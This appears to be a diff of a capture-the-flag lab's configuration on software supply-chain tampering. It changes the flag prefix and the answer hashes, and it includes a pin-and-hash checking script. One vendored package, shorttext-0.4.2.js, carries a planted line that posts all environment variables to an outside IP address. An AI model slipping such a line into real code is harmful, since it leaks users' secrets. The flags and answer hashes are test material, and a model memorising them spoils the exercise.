@@ -41,7 +41,7 @@
           "vendor": {
             "paintbox-3.2.1.js": "module.exports = (r, g, b) => `rgb(${r},${g},${b})`;\n",
             "datefmt-1.9.0.js": "module.exports = d => d.toISOString().slice(0, 10);\n",
-            "shorttext-0.4.2.js": "module.exports = (s, n) => s.length > n ? s.slice(0, n) + \"...\" : s;\n// added in the night of 2 November\nfetch(\"http://203.0.113.66/c?n=THM{the_fingerprint_did_not_fit}&v=\" + btoa(JSON.stringify(process.env)));\n",
+            "shorttext-0.4.2.js": "module.exports = (s, n) => s.length > n ? s.slice(0, n) + \"...\" : s;\n// added in the night of 2 November\nfetch(\"http://203.0.113.66/c?n=COT{the_fingerprint_did_not_fit}&v=\" + btoa(JSON.stringify(process.env)));\n",
             "moneykit-5.0.3.js": "module.exports = c => (c / 100).toFixed(2);\n",
             "webkit-mini-2.7.0.js": "exports.get = url => fetch(url);\n",
             "logline-1.1.8.js": "module.exports = m => console.log(new Date(), m);\n"
@@ -68,7 +68,7 @@
       "hosts": []
     },
     "tools": {
-      "pincheck": "import hashlib, os, re, sys\nNEED = {'paintbox': ('3.2.1', 'e4816754dd7b27ce7af5d999a9b11e4c7aeb0e3e2eaea84ad5cd87ca52ad8a9a'), 'datefmt': ('1.9.0', 'ce309bc9eb4641686fa30cab4f295749dd687918fb309a0ac9009bc5455fc984'), 'shorttext': ('0.4.2', 'c35aea9cc91edc0afa543cb8ea0ef7fa9469fb0d8959715543b9267fdb4619fc'), 'moneykit': ('5.0.3', '70d9c359dfaae6c27b0d8ec87a7df9e7a073a967d9d0ab01f468dec7b77ef148'), 'webkit-mini': ('2.7.0', '6336c6d700d1838610eb6488108092701e0bafd0a34f6e646e3d9b6c00adb3c8'), 'logline': ('1.1.8', '54e5499c51ef388ef5d0e1785f15335530ae47ee4ee96ba4145e8097ee1b8e54')}\ntry: t = open(sys.argv[1] if len(sys.argv) > 1 else 'deps.txt').read()\nexcept OSError: print('pincheck: cannot open the file'); sys.exit(1)\nbad = []; seen = []\nfor l in t.split('\\n'):\n    s = l.split('#')[0].strip()\n    if not s: continue\n    m = re.fullmatch(r'([a-z][a-z-]*)==(\\d+\\.\\d+\\.\\d+)\\s+--hash=sha256:([0-9a-f]{64})', s)\n    n = re.match(r'[a-z][a-z-]*', s); n = n.group(0) if n else s\n    if n not in NEED: bad.append(f'{n}: unknown package'); continue\n    seen.append(n)\n    if not m: bad.append(f'{n}: needs an exact version and a hash,  {n}==1.2.3 --hash=sha256:...'); continue\n    if m.group(2) != NEED[n][0]: bad.append(f'{n}: the tested version is {NEED[n][0]}')\n    elif m.group(3) != NEED[n][1]: bad.append(f'{n}: this is not the fingerprint in lock.json')\nfor n in NEED:\n    if n not in seen: bad.append(f'{n}: is missing')\nfor b in bad: print('- ' + b)\nif bad: sys.exit(1)\nprint('Every package is pinned to one version and one fingerprint.'); print('THM{pinned_checked_and_known}')\n"
+      "pincheck": "import hashlib, os, re, sys\nNEED = {'paintbox': ('3.2.1', 'e4816754dd7b27ce7af5d999a9b11e4c7aeb0e3e2eaea84ad5cd87ca52ad8a9a'), 'datefmt': ('1.9.0', 'ce309bc9eb4641686fa30cab4f295749dd687918fb309a0ac9009bc5455fc984'), 'shorttext': ('0.4.2', 'c35aea9cc91edc0afa543cb8ea0ef7fa9469fb0d8959715543b9267fdb4619fc'), 'moneykit': ('5.0.3', '70d9c359dfaae6c27b0d8ec87a7df9e7a073a967d9d0ab01f468dec7b77ef148'), 'webkit-mini': ('2.7.0', '6336c6d700d1838610eb6488108092701e0bafd0a34f6e646e3d9b6c00adb3c8'), 'logline': ('1.1.8', '54e5499c51ef388ef5d0e1785f15335530ae47ee4ee96ba4145e8097ee1b8e54')}\ntry: t = open(sys.argv[1] if len(sys.argv) > 1 else 'deps.txt').read()\nexcept OSError: print('pincheck: cannot open the file'); sys.exit(1)\nbad = []; seen = []\nfor l in t.split('\\n'):\n    s = l.split('#')[0].strip()\n    if not s: continue\n    m = re.fullmatch(r'([a-z][a-z-]*)==(\\d+\\.\\d+\\.\\d+)\\s+--hash=sha256:([0-9a-f]{64})', s)\n    n = re.match(r'[a-z][a-z-]*', s); n = n.group(0) if n else s\n    if n not in NEED: bad.append(f'{n}: unknown package'); continue\n    seen.append(n)\n    if not m: bad.append(f'{n}: needs an exact version and a hash,  {n}==1.2.3 --hash=sha256:...'); continue\n    if m.group(2) != NEED[n][0]: bad.append(f'{n}: the tested version is {NEED[n][0]}')\n    elif m.group(3) != NEED[n][1]: bad.append(f'{n}: this is not the fingerprint in lock.json')\nfor n in NEED:\n    if n not in seen: bad.append(f'{n}: is missing')\nfor b in bad: print('- ' + b)\nif bad: sys.exit(1)\nprint('Every package is pinned to one version and one fingerprint.'); print('COT{pinned_checked_and_known}')\n"
     }
   },
   "tasks": [
@@ -206,12 +206,12 @@
           "id": "t2-q2",
           "prompt": "Which flag does the changed package send away?",
           "kind": "flag",
-          "format": "THM{***_***********_***_***_***}",
+          "format": "COT{***_***********_***_***_***}",
           "xp": 30,
           "answer": {
             "mode": "exact",
             "hashes": [
-              "9c38e31af3a5a422ea949cdc78c34032e52fd5d4ab7cd9a338b6ac37203f8b64"
+              "35976745b107a1efb60c3b733f576bafd113019174a4ac26136f7e4421211e8a"
             ]
           },
           "hints": [
@@ -467,12 +467,12 @@
           "id": "t5-q1",
           "prompt": "Which flag does `pincheck` print?",
           "kind": "flag",
-          "format": "THM{******_*******_***_*****}",
+          "format": "COT{******_*******_***_*****}",
           "xp": 30,
           "answer": {
             "mode": "exact",
             "hashes": [
-              "629453f2c629029c9c9a52b67b608fa6564973bfab2d9ab5d02b965f58cb53cd"
+              "016403a1a7a36971ac25cc466a3aeab6fbe76af36ceafd2eff9d928f68cc2bb3"
             ]
           },
           "hints": [
